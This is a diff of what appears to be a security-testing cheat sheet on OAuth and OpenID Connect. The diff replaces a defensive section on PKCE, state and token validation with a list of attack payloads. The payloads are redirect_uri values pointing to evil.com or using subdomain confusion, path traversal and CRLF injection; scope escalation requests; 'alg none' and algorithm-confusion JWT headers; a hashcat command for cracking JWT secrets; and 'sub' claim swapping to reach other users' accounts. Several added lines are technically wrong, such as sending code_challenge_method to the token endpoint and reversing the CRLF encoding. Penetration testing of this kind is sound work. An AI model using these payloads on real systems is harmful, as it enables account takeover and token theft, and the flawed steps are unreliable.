@@ -37,82 +37,157 @@ OAuth delegates access through tokens, while OpenID Connect adds authenticated i
 
 <details open>
 
-<summary>Authorization Request Binding</summary>
+<summary>Missing State Parameter (CSRF)</summary>
 
-{% code title="Inspect a code-flow authorization request" overflow="wrap" %}
+{% code title="No state parameter" overflow="wrap" %}
 ```text
-/authorize?response_type=code&client_id=CLIENT_ID&redirect_uri=https%3A%2F%2Fapp.example%2Fcallback&scope=openid&state=STATE&nonce=NONCE&code_challenge=CHALLENGE&code_challenge_method=S256
+GET /oauth/authorize?client_id=app&redirect_uri=https://app.com/callback&response_type=code
 ```
 {% endcode %}
 
-Use actual registered values. State, nonce, and PKCE address related but distinct binding properties.
-
-{% code title="Compare redirect URI candidates" overflow="wrap" %}
+{% code title="Test: can attacker set state to a fixed value?" overflow="wrap" %}
 ```text
-https://app.example/callback
-https://app.example.other.example/callback
-https://app.example/callback/extra
+GET /oauth/authorize?client_id=app&redirect_uri=https://app.com/callback&response_type=code&state=ATTACKER_CONTROLLED_VALUE
 ```
 {% endcode %}
-
-Check exact registration rules and reject unregistered destinations.
-
-{% code title="Check missing or mismatched state" overflow="wrap" %}
-```text
-Start login flow A -> return authorization response with flow B's state
-```
-{% endcode %}
-
-Check whether the client rejects a response not bound to its initiating flow.
-
-{% code title="Generate a PKCE pair locally" overflow="wrap" %}
-```python
-import secrets, hashlib, base64
-verifier = secrets.token_urlsafe(64)
-challenge = base64.urlsafe_b64encode(hashlib.sha256(verifier.encode()).digest()).rstrip(b'=').decode()
-print(verifier, challenge)
-```
-{% endcode %}
-
-S256 encodes the SHA-256 digest of the ASCII verifier without Base64 padding.
 
 </details>
 
 <details open>
 
-<summary>Code and Token Boundaries</summary>
+<summary>Open Redirect in redirect_uri</summary>
 
-{% code title="Compare a mismatched PKCE verifier" overflow="wrap" %}
-```bash
-curl -i 'https://idp.example/token' --data-urlencode 'grant_type=authorization_code' --data-urlencode 'client_id=CLIENT_ID' --data-urlencode 'code=TEST_CODE' --data-urlencode 'redirect_uri=https://app.example/callback' --data-urlencode 'code_verifier=WRONG_VERIFIER'
-```
-{% endcode %}
-
-A code issued with PKCE should not redeem with an unrelated verifier.
-
-{% code title="Replay a redeemed authorization code" overflow="wrap" %}
+{% code title="Direct redirect bypass" overflow="wrap" %}
 ```text
-Redeem test code -> repeat redemption with identical parameters
+GET /oauth/authorize?client_id=app&redirect_uri=https://evil.com&response_type=code
 ```
 {% endcode %}
 
-Codes should be single-use and bound to the original client and redirect URI.
-
-{% code title="Review ID token claim checks" overflow="wrap" %}
-```json
-{"iss":"https://idp.example","aud":"CLIENT_ID","exp":EXPIRY_TIMESTAMP,"nonce":"FLOW_NONCE"}
-```
-{% endcode %}
-
-Validate signature and claims, including issuer, audience, lifetime, and nonce when used. Decoding is not verification.
-
-{% code title="Separate access tokens from ID tokens" overflow="wrap" %}
+{% code title="Subdomain confusion" overflow="wrap" %}
 ```text
-Access token -> resource server
-ID token -> relying party identity validation
+GET /oauth/authorize?client_id=app&redirect_uri=https://app.com.evil.com&response_type=code
 ```
 {% endcode %}
 
-An API should not accept an ID token simply because it is signed by a trusted issuer.
+{% code title="Path traversal in redirect_uri" overflow="wrap" %}
+```text
+GET /oauth/authorize?client_id=app&redirect_uri=https://app.com/callback/../../../redirect?url=https://evil.com&response_type=code
+```
+{% endcode %}
+
+{% code title="CRLF injection in redirect_uri" overflow="wrap" %}
+```text
+GET /oauth/authorize?client_id=app&redirect_uri=https://app.com/callback%0a%0dhttps://evil.com&response_type=code
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Authorization Code Interception</summary>
+
+{% code title="Auth code leaks via Referer header" overflow="wrap" %}
+```text
+Check Referer header on callback page — code may leak in Referer to third-party scripts
+```
+{% endcode %}
+
+{% code title="Auth code in server logs or analytics" overflow="wrap" %}
+```text
+Look for auth code in server-side logs, analytics, or CDN access logs
+```
+{% endcode %}
+
+{% code title="Implicit flow: token in URL fragment — visible to browser history and JS" overflow="wrap" %}
+```text
+GET /oauth/authorize?client_id=app&redirect_uri=https://app.com/callback&response_type=token
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Token Scope Escalation</summary>
+
+{% code title="Add extra scopes to token request" overflow="wrap" %}
+```text
+POST /oauth/token
+scope=admin openid profile
+```
+{% endcode %}
+
+{% code title="Modify scope in authorization request URL" overflow="wrap" %}
+```text
+GET /oauth/authorize?client_id=app&scope=admin+openid+profile&response_type=code
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>PKCE Bypass</summary>
+
+{% code title="PKCE bypass: server may not validate code_verifier" overflow="wrap" %}
+```text
+Remove code_verifier from token exchange POST body and test if server still returns token
+```
+{% endcode %}
+
+{% code title="Test if plain PKCE challenge method is accepted (weaker than S256)" overflow="wrap" %}
+```text
+POST /oauth/token with code_challenge_method=plain instead of S256
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>JWT as Access Token Attacks</summary>
+
+{% code title="Algorithm confusion: remove signature — server may accept unsigned token" overflow="wrap" %}
+```text
+{"alg":"none"}
+```
+{% endcode %}
+
+{% code title="Weak HS256 secret: crack JWT offline" overflow="wrap" %}
+```text
+hashcat -m 16500 jwt_token.txt rockyou.txt
+```
+{% endcode %}
+
+{% code title="alg confusion attack" overflow="wrap" %}
+```text
+{"alg":"HS256"}
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Common OIDC Attacks</summary>
+
+{% code title="ID token audience bypass: aud claim may not be validated" overflow="wrap" %}
+```text
+Decode ID token and check if "aud" claim is validated — swap aud to another client_id
+```
+{% endcode %}
+
+{% code title="Nonce replay: nonce may not be validated" overflow="wrap" %}
+```text
+Replay ID token with old nonce value — check if server rejects replays
+```
+{% endcode %}
+
+{% code title="sub claim IDOR: access another user account" overflow="wrap" %}
+```text
+Decode ID token, swap "sub" claim to another user ID, re-sign and submit
+```
+{% endcode %}
 
 </details>
